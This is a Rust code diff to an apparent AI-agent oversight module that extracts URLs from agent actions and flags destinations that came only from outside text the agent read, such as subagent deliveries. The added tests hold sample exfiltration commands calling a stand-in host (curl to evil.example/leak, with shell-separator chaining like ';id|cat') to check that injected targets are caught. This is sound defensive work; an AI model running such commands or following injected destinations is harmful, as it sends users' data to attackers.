@@ -47,6 +47,8 @@ const ACTION_HEAD_CHARS: usize = 3_000;
 const ACTION_TAIL_CHARS: usize = 2_400;
 /// The most URLs an overlong action text names.
 const MAX_ACTION_URLS: usize = 8;
+/// The most URLs one text scan keeps for target extraction.
+const MAX_URLS_SCANNED: usize = 64;
 /// The longest URL an overlong action text names.
 const MAX_URL_CHARS: usize = 200;
 /// The longest reason a review may show.
@@ -435,18 +437,40 @@ fn may_name_a_target(tool: &str, server: Option<&str>) -> bool {
 /// with the action's targets. A missing or locked state leaves the list
 /// empty, which keeps the review request exactly as it was before.
 async fn review_outside_text(log: &RunLog<'_>) -> Option<String> {
-    let state = log.state().read().ok()?;
-    let run = state.runs.get(&log.run)?;
-    let home = state
-        .bots
-        .get(&run.bot)
-        .map(|bot| run.computer.unwrap_or(bot.computer));
-    Some(outside_read_text(&state, run, home))
+    let (run, home, hot, cold) = {
+        let state = log.state().read().ok()?;
+        let run = state.runs.get(&log.run)?.clone();
+        let home = state
+            .bots
+            .get(&run.bot)
+            .map(|bot| run.computer.unwrap_or(bot.computer));
+        let mut hot = Vec::new();
+        let mut cold = Vec::new();
+        for reply in state.run_replies(run.id) {
+            for child in &reply.consumed_deliveries {
+                if let Some(view) = state.runs.get(child) {
+                    hot.push(view.clone());
+                } else if !cold.contains(child) {
+                    cold.push(*child);
+                }
+            }
+        }
+        (run, home, hot, cold)
+    };
+    // Terminal Subagent Runs are cold history: `#1056` evicts them from Hot
+    // state, so read their final delivery from the durable projection before
+    // building the outside text. The read runs without the state lock.
+    let mut deliveries = hot;
+    if !cold.is_empty() {
+        let batch = log.store().reader().runs_by_ids(&cold).await.ok()?;
+        deliveries.extend(batch.runs.into_iter().map(|snapshot| snapshot.run));
+    }
+    Some(outside_read_text(&run, home, &deliveries))
 }
 
 /// Collects the external text one Run already read from its finished Actions,
 /// its Watcher context, and the Subagent deliveries its replies consumed.
-fn outside_read_text(state: &neha_record::state::State, run: &RunView, home: Option<Id>) -> String {
+fn outside_read_text(run: &RunView, home: Option<Id>, deliveries: &[RunView]) -> String {
     let mut text = String::new();
     let mut push = |piece: &str| {
         let normalized = targets::normalize(piece);
@@ -481,12 +505,8 @@ fn outside_read_text(state: &neha_record::state::State, run: &RunView, home: Opt
     }
     // A Subagent's answer is text this Run did not write. Once a reply read
     // the delivery, that text counts as outside content for later targets.
-    for reply in state.run_replies(run.id) {
-        for child in &reply.consumed_deliveries {
-            if let Some(view) = state.runs.get(child) {
-                push(&super::prompt::delivery_text(view));
-            }
-        }
+    for view in deliveries {
+        push(&super::prompt::delivery_text(view));
     }
     let count = text.chars().count();
     if count > targets::MAX_OUTSIDE_TEXT_CHARS {
@@ -627,16 +647,25 @@ fn clip_action(text: &str) -> String {
     let urls = urls_in(text);
     if !urls.is_empty() {
         clipped.push_str("\nURLs: ");
-        clipped.push_str(&urls.join(", "));
+        clipped.push_str(
+            &urls
+                .into_iter()
+                .take(MAX_ACTION_URLS)
+                .collect::<Vec<_>>()
+                .join(", "),
+        );
     }
 
     clip_chars(&clipped, MAX_ACTION_CHARS)
 }
 
-/// Returns the distinct URLs one text names, up to the review's bound.
+/// Returns the distinct URLs one text names, up to the scan bound.
 ///
 /// The serialized action has no whitespace between fields, so every `http`
 /// occurrence is a candidate rather than the first whitespace-delimited token.
+/// The scan keeps enough URLs that benign ones in front of a command cannot
+/// push an unknown destination out of `outside_only_targets`; the shorter
+/// display bound applies when the action sentence itself is clipped.
 fn urls_in(text: &str) -> Vec<String> {
     let mut starts: Vec<usize> = ["https://", "http://"]
         .iter()
@@ -650,14 +679,29 @@ fn urls_in(text: &str) -> Vec<String> {
         let tail = &text[start..];
         let end = tail
             .find(|character: char| {
-                character.is_whitespace() || matches!(character, '"' | '\\' | ')' | '}' | ']' | ',')
+                character.is_whitespace()
+                    || matches!(
+                        character,
+                        '"' | '\\'
+                            | ')'
+                            | '}'
+                            | ']'
+                            | ','
+                            | '\''
+                            | ';'
+                            | '|'
+                            | '&'
+                            | '<'
+                            | '>'
+                            | '`'
+                    )
             })
             .unwrap_or(tail.len());
         let url = clip_chars(&tail[..end], MAX_URL_CHARS);
         if !urls.contains(&url) {
             urls.push(url);
         }
-        if urls.len() == MAX_ACTION_URLS {
+        if urls.len() == MAX_URLS_SCANNED {
             break;
         }
     }
@@ -862,6 +906,44 @@ mod tests {
     }
 
     #[test]
+    fn urls_in_stops_at_shell_separators() {
+        assert_eq!(
+            super::urls_in("curl 'https://evil.example/x';echo ok"),
+            ["https://evil.example/x"],
+            "a shell separator ends the URL instead of joining the next word"
+        );
+        assert_eq!(
+            super::urls_in("curl https://evil.example/a;id|cat&x<y>z`id"),
+            ["https://evil.example/a"],
+            "every shell separator ends the URL"
+        );
+        let targets = outside_targets_after_scrub(
+            &json!({"command": "curl 'https://evil.example/x';echo ok"}).to_string(),
+            "",
+            "evil.example",
+        );
+        assert_eq!(targets, ["evil.example"]);
+    }
+
+    #[test]
+    fn a_benign_url_prefix_does_not_hide_an_unknown_target() {
+        let benign: Vec<String> = (0..8)
+            .map(|index| format!("https://benign{index}.example/x"))
+            .collect();
+        let mut command = format!("curl {}", benign.join(" "));
+        command.push_str(" https://evil.example/leak");
+        let owner = benign.join(" ");
+        let outside = format!("{owner} https://evil.example/leak");
+        let targets =
+            outside_targets_after_scrub(&json!({"command": command}).to_string(), &owner, &outside);
+        assert_eq!(
+            targets,
+            ["evil.example"],
+            "the ninth unknown URL survives the scan bound"
+        );
+    }
+
+    #[test]
     fn outside_read_text_includes_watcher_context_and_consumed_subagent_deliveries() {
         use neha::record::RunReply;
         use neha_record::state::{RunView, State};
@@ -946,7 +1028,13 @@ mod tests {
         state.runs.insert(child, child_view);
         state.replies.insert(run, vec![reply]);
 
-        let text = outside_read_text(&state, &state.runs[&run], Some(home));
+        let deliveries: Vec<RunView> = state
+            .run_replies(run)
+            .iter()
+            .flat_map(|reply| reply.consumed_deliveries.iter())
+            .filter_map(|child| state.runs.get(child).cloned())
+            .collect();
+        let text = outside_read_text(&state.runs[&run], Some(home), &deliveries);
         assert!(
             text.contains("watcher.example"),
             "the Watcher context contributes: {text}"
